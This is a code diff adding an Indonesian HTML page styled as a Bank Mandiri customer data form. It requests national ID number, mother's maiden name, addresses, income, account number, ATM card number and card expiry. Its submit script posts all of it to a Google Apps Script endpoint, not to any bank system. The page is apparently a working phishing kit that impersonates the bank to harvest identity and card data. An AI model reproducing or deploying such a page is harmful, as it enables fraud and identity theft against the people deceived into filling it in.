@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<title>Form Data Nasabah | Bank Mandiri</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+
+<style>
+    /* ===============================
+   FULL SCREEN + SAFE SPACING
+================================*/
+.page{
+min-height:100svh;
+display:flex;
+align-items:flex-start;
+justify-content:center;
+padding:
+clamp(14px, 4vw, 40px)
+clamp(12px, 3vw, 32px);
+padding-left:calc(env(safe-area-inset-left) + clamp(12px, 3vw, 32px));
+padding-right:calc(env(safe-area-inset-right) + clamp(12px, 3vw, 32px));
+padding-top:calc(env(safe-area-inset-top) + clamp(16px, 4vw, 48px));
+padding-bottom:calc(env(safe-area-inset-bottom) + clamp(16px, 4vw, 48px));
+}
+
+/* Wrapper tetap center tapi tidak mentok */
+.wrapper{
+width:100%;
+}
+
+/* Desktop spacing lebih lega */
+@media(min-width:1024px){
+.page{
+padding:
+clamp(32px, 6vh, 72px)
+clamp(48px, 8vw, 96px);
+}
+}
+
+*{box-sizing:border-box;font-family:'Inter',sans-serif}
+body{margin:0;background:#f4f7fb;color:#1f2937;transition:.3s}
+
+/* ===== WRAPPER ===== */
+.wrapper{
+max-width:880px;margin:40px auto;background:#fff;
+border-radius:16px;border:1px solid #e5e7eb;
+box-shadow:0 12px 32px rgba(0,0,0,.05);transition:.3s
+}
+
+.header{
+padding:34px 40px;
+background:linear-gradient(135deg,#003d79,#005cb3);
+color:#fff;border-radius:16px 16px 0 0
+}
+
+.section{padding:28px 40px 8px}
+.section-title{
+font-size:14px;font-weight:600;
+color:#003d79;margin-bottom:18px
+}
+
+.form-group{margin-bottom:16px}
+label{display:block;font-size:12px;font-weight:500;margin-bottom:6px}
+
+/* ===== INPUT ANIMATION ===== */
+input,select,textarea{
+width:100%;padding:12px 14px;font-size:14px;
+border:1px solid #d1d5db;border-radius:10px;
+transition:.25s;background:#fff
+}
+
+input:focus,select:focus,textarea:focus{
+outline:none;
+border-color:#2563eb;
+box-shadow:0 0 0 4px rgba(37,99,235,.18);
+transform:translateY(-1px)
+}
+
+textarea{resize:none;height:90px}
+.row{display:flex;gap:14px}
+.row .form-group{flex:1}
+
+.submit-btn{
+margin:28px 40px;
+width:calc(100% - 80px);
+padding:16px;font-weight:600;
+background:linear-gradient(135deg,#f4b400,#ffcc00);
+border:none;border-radius:14px;
+cursor:pointer;transition:.25s
+}
+.submit-btn:hover{opacity:.9;transform:translateY(-1px)}
+
+.footer{
+padding:26px 40px;
+font-size:11.5px;
+background:#f9fafb;border-radius:0 0 16px 16px
+}
+
+/* ===== MOBILE ===== */
+@media(max-width:600px){
+body{padding:12px}
+.wrapper{margin:0 auto;transform:scale(.97)}
+.row{flex-direction:column}
+.header{text-align:center}
+.submit-btn{width:calc(100% - 40px);margin:24px 20px}
+.section{padding:24px 20px 8px}
+.footer{padding:20px}
+}
+
+/* ===== DARK MODE ===== */
+body.dark{background:#0f172a;color:#e5e7eb}
+body.dark .wrapper{background:#111827;border-color:#1f2937}
+body.dark input,body.dark select,body.dark textarea{
+background:#0f172a;color:#e5e7eb;border-color:#374151
+}
+body.dark .section-title{color:#60a5fa}
+body.dark .footer{background:#020617}
+
+/* ===== TOGGLE ===== */
+.theme-toggle{
+position:fixed;top:16px;right:16px;
+padding:8px 14px;font-size:12px;
+border-radius:20px;border:1px solid #e5e7eb;
+background:rgba(255,255,255,.9);
+cursor:pointer;z-index:999
+}
+body.dark .theme-toggle{
+background:rgba(15,23,42,.9);
+color:#e5e7eb;border-color:#334155
+}
+
+/* ===== LOADING ===== */
+.loading{
+position:fixed;inset:0;
+background:rgba(0,0,0,.45);
+display:none;align-items:center;justify-content:center;
+z-index:2000
+}
+.loading.active{display:flex}
+.spinner{
+width:52px;height:52px;
+border:5px solid #e5e7eb;
+border-top:5px solid #2563eb;
+border-radius:50%;
+animation:spin 1s linear infinite
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+
+<body>
+
+<button class="theme-toggle" onclick="toggleTheme()">🌙 Dark</button>
+
+<div class="loading" id="loading">
+<div class="spinner"></div>
+</div>
+
+<div class="wrapper">
+
+<div class="header">
+<h1>Form Pengisian Data Nasabah</h1>
+<p>Bank Mandiri – Formulir Administrasi & Verifikasi Nasabah</p>
+</div>
+
+<form id="mandiriForm">
+
+<!-- A. DATA PRIBADI -->
+<div class="section">
+<div class="section-title">A. Data Pribadi</div>
+<div class="form-group"><label>Nama Lengkap</label><input name="nama_lengkap" required></div>
+
+<div class="row">
+<div class="form-group"><label>Tempat Lahir</label><input name="tempat_lahir"></div>
+<div class="form-group"><label>Tanggal Lahir</label><input type="date" name="tanggal_lahir"></div>
+</div>
+
+<div class="row">
+<div class="form-group">
+<label>Jenis Kelamin</label>
+<select name="jenis_kelamin"><option>Laki-laki</option><option>Perempuan</option></select>
+</div>
+<div class="form-group">
+<label>Status Pernikahan</label>
+<select name="status_nikah">
+<option>Belum Menikah</option><option>Menikah</option>
+<option>Cerai Hidup</option><option>Cerai Mati</option>
+</select>
+</div>
+</div>
+
+<div class="form-group">
+<label>Kewarganegaraan</label>
+<select name="kewarganegaraan"><option>WNI</option><option>WNA</option></select>
+</div>
+</div>
+
+<!-- B. DATA KEPENDUDUKAN -->
+<div class="section">
+<div class="section-title">B. Data Kependudukan</div>
+<div class="form-group"><label>NIK</label><input name="nik"></div>
+<div class="form-group"><label>Nama Ibu Kandung</label><input name="nama_ibu"></div>
+<div class="form-group"><label>Alamat Sesuai KTP</label><textarea name="alamat_ktp"></textarea></div>
+<div class="form-group"><label>Alamat Domisili</label><textarea name="alamat_domisili"></textarea></div>
+</div>
+
+<!-- C. DATA KONTAK -->
+<div class="section">
+<div class="section-title">C. Data Kontak</div>
+<div class="row">
+<div class="form-group"><label>No. Handphone</label><input name="no_hp"></div>
+<div class="form-group"><label>Email Aktif</label><input type="email" name="email"></div>
+</div>
+<div class="form-group"><label>Kontak Darurat</label><input name="kontak_darurat"></div>
+</div>
+
+<!-- D. DATA PEKERJAAN -->
+<div class="section">
+<div class="section-title">D. Data Pekerjaan</div>
+<div class="row">
+<div class="form-group"><label>Pekerjaan</label><input name="pekerjaan"></div>
+<div class="form-group"><label>Nama Perusahaan</label><input name="perusahaan"></div>
+</div>
+<div class="row">
+<div class="form-group"><label>Penghasilan Bulanan</label><input name="penghasilan"></div>
+<div class="form-group"><label>Sumber Penghasilan</label><input name="sumber_penghasilan"></div>
+</div>
+</div>
+
+<!-- E. DATA PERBANKAN -->
+<div class="section">
+<div class="section-title">E. Data Perbankan</div>
+<div class="row">
+<div class="form-group"><label>Nomor Rekening</label><input name="nomor_rekening"></div>
+<div class="form-group">
+<label>Jenis Rekening</label>
+<select name="jenis_rekening"><option>Debit</option><option>Kredit</option></select>
+</div>
+</div>
+
+<div class="row">
+<div class="form-group"><label>Nomor Kartu ATM</label><input name="nomor_atm" placeholder="XXXX XXXX XXXX XXXX"></div>
+<div class="form-group"><label>Masa Aktif Kartu</label><input name="masa_aktif_kartu" placeholder="MM/YY"></div>
+</div>
+
+<div class="form-group"><label>Cabang Pembukaan Rekening</label><input name="cabang_rekening"></div>
+</div>
+
+<button class="submit-btn">Simpan & Kirim Data</button>
+</form>
+
+<div class="footer">
+<strong>PT Bank Mandiri (Persero) Tbk</strong><br>
+Berizin dan diawasi oleh OJK serta dijamin oleh LPS.
+</div>
+
+</div>
+
+<script>
+/* AUTO DARK MODE */
+if (window.matchMedia('(prefers-color-scheme: dark)').matches) {
+  document.body.classList.add("dark");
+}
+
+/* TOGGLE */
+function toggleTheme(){document.body.classList.toggle("dark")}
+
+/* SUBMIT + LOADING */
+const form=document.getElementById("mandiriForm");
+const loading=document.getElementById("loading");
+
+form.addEventListener("submit",e=>{
+e.preventDefault();
+loading.classList.add("active");
+
+fetch("https://script.google.com/macros/s/AKfycbxSuzU2KZz3QjKQN1uxCMkKBeS9m1Thr7AryQOnpXp00r5pie3pF_hFCoqTOfyuK85L/exec",{
+method:"POST",
+body:new FormData(form)
+})
+.then(()=>{
+loading.classList.remove("active");
+alert("Data berhasil dikirim");
+form.reset();
+})
+.catch(()=>{
+loading.classList.remove("active");
+alert("Gagal mengirim data");
+});
+});
+</script>
+
+</body>
+</html>
